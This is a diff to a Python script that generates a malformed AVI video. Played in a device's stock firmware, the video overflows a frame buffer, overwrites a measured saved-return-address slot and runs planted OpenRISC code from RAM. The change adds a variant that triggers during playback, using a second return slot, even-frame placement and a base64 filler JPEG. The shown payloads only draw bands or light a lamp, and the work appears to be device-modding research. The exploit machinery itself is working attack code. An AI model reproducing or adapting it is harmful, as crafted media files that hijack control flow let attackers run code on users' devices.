@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """Build the code-launch AVI of ../video-codelaunch.md.
 
-    python3 mkcodelaunch.py OUT.avi [--marker | --lamp]
+    python3 mkcodelaunch.py OUT.avi [--marker | --lamp] [--on-play]
 
 A single malformed AVI that, played in the stock firmware's Play Back page, overruns the first
 frame buffer, redirects a saved return address, and runs our own OpenRISC code in RAM.  By default
@@ -26,7 +26,9 @@ FRAME_BUFFER = 0x02151e00   # first video frame buffer (../video-parser.md, find
 PAYLOAD_AT   = 0x02151e08   # where the '00dc' chunk data actually lands (buffer + 8)
 RAM_END      = 0x02400000   # DDR end; writes past here are dropped
 CODE_ADDR = 0x02152000 # where we plant our code (low in the buffer, never a return slot)
-RETURN_SLOT    = 0x023ffeac # the one saved-r9 slot the surviving return path reads (measured)
+RETURN_SLOT    = 0x023ffeac # saved-r9 slot read on PAGE OPEN (frame 0 preview); measured
+RETURN_SLOT_PLAY = 0x023fff14 # saved-r9 slot read while PLAYING frame ON_PLAY_FRAME (measured for FILLER_JPEG)
+ON_PLAY_FRAME  = 2          # even frame -> buffer A at FRAME_BUFFER, so the same CODE_ADDR/layout as frame 0
 
 
 # --- tiny OpenRISC assembler (little-endian words, NO branch delay slots) -----------------------
@@ -158,7 +160,7 @@ def avi(frame0):
     return b'RIFF' + struct.pack('<I', len(rest) + 4) + b'AVI ' + rest
 
 
-def code_frame(draw=True, lamp=False):
+def code_frame(draw=True, lamp=False, return_slot=None):
     """The oversized first frame: a self-addressing fill with our code planted and one slot bent.
 
     Each 4-byte word holds its own landing address ("cookie").  Because every word is then a valid
@@ -177,8 +179,69 @@ def code_frame(draw=True, lamp=False):
     code += b'\0' * ((-len(code)) % 4)
     for i in range(len(code) // 4):
         words[off(CODE_ADDR) + i] = struct.unpack('<I', code[4 * i:4 * i + 4])[0]
-    words[off(RETURN_SLOT)] = CODE_ADDR               # bend the redirected return to our code
+    slot = RETURN_SLOT if return_slot is None else return_slot
+    words[off(slot)] = CODE_ADDR                     # bend the redirected return to our code
     return b''.join(struct.pack('<I', w & 0xffffffff) for w in words)
+
+
+
+# --- trigger on PLAY instead of on page open --------------------------------------------------
+# Opening the Play Back page reads only frame 0 (a preview); playing then streams later frames,
+# double-buffered (even frame -> buffer A 0x02151e00, odd -> buffer B 0x021d1e00).  Put the blob on
+# an even frame >= 2 so it lands in buffer A with the same layout as the frame-0 build, and surround
+# it with a valid filler JPEG so the preview and the earlier frame decode cleanly.  Measured in emu.
+import base64 as _base64
+FILLER_JPEG = _base64.b64decode("".join("""
+/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAoHBwgHBgoICAgLCgoLDhgQDg0NDh0VFhEYIx8lJCIfIiEmKzcvJik0KSEiMEExNDk7
+Pj4+JS5ESUM8SDc9Pjv/2wBDAQoLCw4NDhwQEBw7KCIoOzs7Ozs7Ozs7Ozs7Ozs7Ozs7Ozs7Ozs7Ozs7Ozs7Ozs7Ozs7Ozs7Ozs7
+Ozs7Ozs7Ozv/wAARCADwAUADASIAAhEBAxEB/8QAHwAAAQUBAQEBAQEAAAAAAAAAAAECAwQFBgcICQoL/8QAtRAAAgEDAwIEAwUF
+BAQAAAF9AQIDAAQRBRIhMUEGE1FhByJxFDKBkaEII0KxwRVS0fAkM2JyggkKFhcYGRolJicoKSo0NTY3ODk6Q0RFRkdISUpTVFVW
+V1hZWmNkZWZnaGlqc3R1dnd4eXqDhIWGh4iJipKTlJWWl5iZmqKjpKWmp6ipqrKztLW2t7i5usLDxMXGx8jJytLT1NXW19jZ2uHi
+4+Tl5ufo6erx8vP09fb3+Pn6/8QAHwEAAwEBAQEBAQEBAQAAAAAAAAECAwQFBgcICQoL/8QAtREAAgECBAQDBAcFBAQAAQJ3AAEC
+AxEEBSExBhJBUQdhcRMiMoEIFEKRobHBCSMzUvAVYnLRChYkNOEl8RcYGRomJygpKjU2Nzg5OkNERUZHSElKU1RVVldYWVpjZGVm
+Z2hpanN0dXZ3eHl6goOEhYaHiImKkpOUlZaXmJmaoqOkpaanqKmqsrO0tba3uLm6wsPExcbHyMnK0tPU1dbX2Nna4uPk5ebn6Onq
+8vP09fb3+Pn6/9oADAMBAAIRAxEAPwDiqKKK+sPNCiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAK
+KKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKA
+CiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiii
+gAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKvf2b/02/wDHf/r0f2b/ANNv/Hf/AK9ed/amE/n/AAf+
+R6/9iZh/z7/GP+ZRoq9/Zv8A02/8d/8Ar0f2b/02/wDHf/r0f2phP5/wf+Qf2JmH/Pv8Y/5lGir39m/9Nv8Ax3/69H9m/wDTb/x3
+/wCvR/amE/n/AAf+Qf2JmH/Pv8Y/5lGir39m/wDTb/x3/wCvUVxafZ4w+/dk4xjFXTzDDVJKEZavyf8AkZ1cpxtGDqThZLzX+ZWo
+ooruPMCiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKANyiiivzk/Xgooo
+oAKKKKACquo/8e6/7/8AQ1aqrqP/AB7r/v8A9DXbl/8AvUPU83Nf9yqehm0UUV9yfmYUUUUAFFFFABRRRQAUUUUAFFFFABRRRQAU
+UUUAFFFFABRRRQAUUUUAFFFFABRRRQAUUUUAFFFFABRRRQBuUUUV+cn68FFFFABRRRQAVV1H/j3X/f8A6GrVVdR/491/3/6Gu3L/
+APeoep5ua/7lU9DNooor7k/MwooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKAC
+iiigDcooor85P14KKKKACiiigAqrqP8Ax7r/AL/9DVqquo/8e6/7/wDQ125f/vUPU83Nf9yqehm0UUV9yfmYUUUUAFFFFABRRRQA
+UUUUAFFFFABRRRQAUUUUAFFFFABRRRQAUUUUAFFFFABRRRQAUUUUAFFFFABRRRQBuUUUV+cn68FFFFABRRRQAVV1H/j3X/f/AKGr
+VVdR/wCPdf8Af/oa7cv/AN6h6nm5r/uVT0M2iiivuT8zCiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAoo
+ooAKKKKACiiigAooooAKKKKANyiiivzk/XgooooAKKKKACquo/8AHuv+/wD0NWqq6j/x7r/v/wBDXbl/+9Q9Tzc1/wByqehm0UUV
+9yfmYUUUUAFFFFABRRRQAUUUUAFFFFABRRRQAUUUUAFFFFABRRRQAUUUUAFFFFABRRRQAUUUUAFFFFABRRRQBuUUUV+cn68FFFFA
+BRRRQAVV1H/j3X/f/oatVV1H/j3X/f8A6Gu3L/8Aeoep5ua/7lU9DNooor7k/MwooooAKKKKACiiigAooooAKKKKACiiigAooooA
+KKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigCTz5v+er/99Gjz5v8Anq//AH0ajorP2VP+Vfca+3rfzP72SefN/wA9X/76
+NHnzf89X/wC+jUdFHsqf8q+4Pb1v5n97JPPm/wCer/8AfRo8+b/nq/8A30ajoo9lT/lX3B7et/M/vZJ583/PV/8Avo01pJHGGdmH
+oTmm0UKnBO6SE61SSs5P7wooorQzCiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAoo
+ooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAK
+KKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKA
+CiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiii
+gAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAooooAKKKKACiiigAoo
+ooAKKKKACiiigAooooAKKKKACiiigAooooA//9k=
+""".split()))   # a valid 320x240 baseline JPEG; content does not matter, only that it decodes
+
+
+def _load_mkavi():
+    import importlib.util as _u, pathlib as _p
+    s = _u.spec_from_file_location('mkavi', _p.Path(__file__).resolve().parent / 'mkavi.py')
+    m = _u.module_from_spec(s); s.loader.exec_module(m); return m
+
+
+def avi_on_play(blob, payload_index=ON_PLAY_FRAME):
+    """Wrap `blob` as frame `payload_index` of a playable MJPEG AVI (filler JPEG elsewhere), so the
+    overflow fires when the clip is PLAYED, not when the page opens.  `blob` must be built with
+    return_slot=RETURN_SLOT_PLAY.  Reuses mkavi.avi (the proven multi-frame assembler)."""
+    assert payload_index >= 2 and payload_index % 2 == 0, "payload frame must be even and >= 2 (buffer A)"
+    mkavi = _load_mkavi()
+    frames = [FILLER_JPEG] * mkavi.FRAMES
+    frames[payload_index] = blob
+    return mkavi.avi(frames, [bytes(1600)] * mkavi.FRAMES)
 
 
 if __name__ == '__main__':
@@ -187,6 +250,13 @@ if __name__ == '__main__':
     draw = not lamp and '--marker' not in sys.argv[1:]
     if not args:
         sys.exit(__doc__)
-    open(args[0], 'wb').write(avi(code_frame(draw, lamp)))
+    on_play = '--on-play' in sys.argv[1:]
+    if on_play:
+        data = avi_on_play(code_frame(draw, lamp, return_slot=RETURN_SLOT_PLAY))
+        slot, when = RETURN_SLOT_PLAY, f'on play (frame {ON_PLAY_FRAME})'
+    else:
+        data = avi(code_frame(draw, lamp))
+        slot, when = RETURN_SLOT, 'on page open (frame 0)'
+    open(args[0], 'wb').write(data)
     kind = 'light the lamp (PB0)' if lamp else 'draw six grey bands' if draw else 'marker only'
-    print(f"wrote {args[0]} ({kind}); code at {CODE_ADDR:#x}, return slot {RETURN_SLOT:#x}")
+    print(f"wrote {args[0]} ({kind}); {when}; code at {CODE_ADDR:#x}, return slot {slot:#x}")
